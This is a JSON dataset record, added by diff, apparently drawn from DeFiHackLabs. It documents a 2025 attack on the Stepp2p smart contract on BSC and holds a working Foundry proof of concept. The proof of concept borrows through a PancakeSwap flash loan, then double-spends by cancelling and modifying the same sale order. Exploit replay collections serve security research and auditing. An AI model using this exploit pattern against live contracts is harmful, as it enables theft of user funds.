@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250701_stepp2p",
+  "slug": "stepp2p_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Stepp2p",
+  "attack_date": "2025-07-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x99855380e5f48db0a6babeae312b80885a816dce#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 43k USD\n// Attacker : https://bscscan.com/address/0xd7235d08a48cbd3f63b9faa16130f2fdb50b2341\n// Attack Contract : https://bscscan.com/address/0x399eff46b7d458575ebbbb572098e62e38f3c993\n// Vulnerable Contract : https://bscscan.com/address/0x99855380e5f48db0a6babeae312b80885a816dce\n// Attack Tx : https://bscscan.com/tx/0xe94752783519da14315d47cde34da55496c39546813ef4624c94825e2d69c6a8\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x99855380e5f48db0a6babeae312b80885a816dce#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1946887946877149520\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant PANCAKE_V3_USDC_USDT = 0x4f31Fa980a675570939B737Ebdde0471a4Be40Eb;\naddress constant STEPP2P = 0x99855380E5f48Db0a6BABeAe312B80885a816DCe;\naddress constant BSC_USD = 0x55d398326f99059fF775485246999027B3197955;\n\ncontract Stepp2p is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 54653987 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = BSC_USD;\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        bytes memory data = \"0x623269464a7178\";\n        IPancakeV3PoolActions(PANCAKE_V3_USDC_USDT).flash(address(this), 50_000 ether, 0, data);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) public {\n        uint256 amount = IERC20(BSC_USD).balanceOf(STEPP2P);\n\n        IERC20(BSC_USD).approve(STEPP2P, amount);\n        uint256 saleId = IStepp2p(STEPP2P).createSaleOrder(amount);\n        // cancelSaleOrder + modifySaleOrder on same saleId both transfer funds — results in double spend.\n        IStepp2p(STEPP2P).cancelSaleOrder(saleId);\n        IStepp2p(STEPP2P).modifySaleOrder(saleId, amount, false);\n\n        IERC20(BSC_USD).transfer(PANCAKE_V3_USDC_USDT, 50_000 ether + fee0);\n    }\n}\n\ninterface IStepp2p {\n    function createSaleOrder(uint256 _amount) external returns (uint256);\n    function cancelSaleOrder(uint256 _saleId) external;\n    function modifySaleOrder(uint256 _saleId, uint256 _modifyAmount, bool isPostive) external;\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-07/Stepp2p_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1946887946877149520"
+    ]
+  }
+}
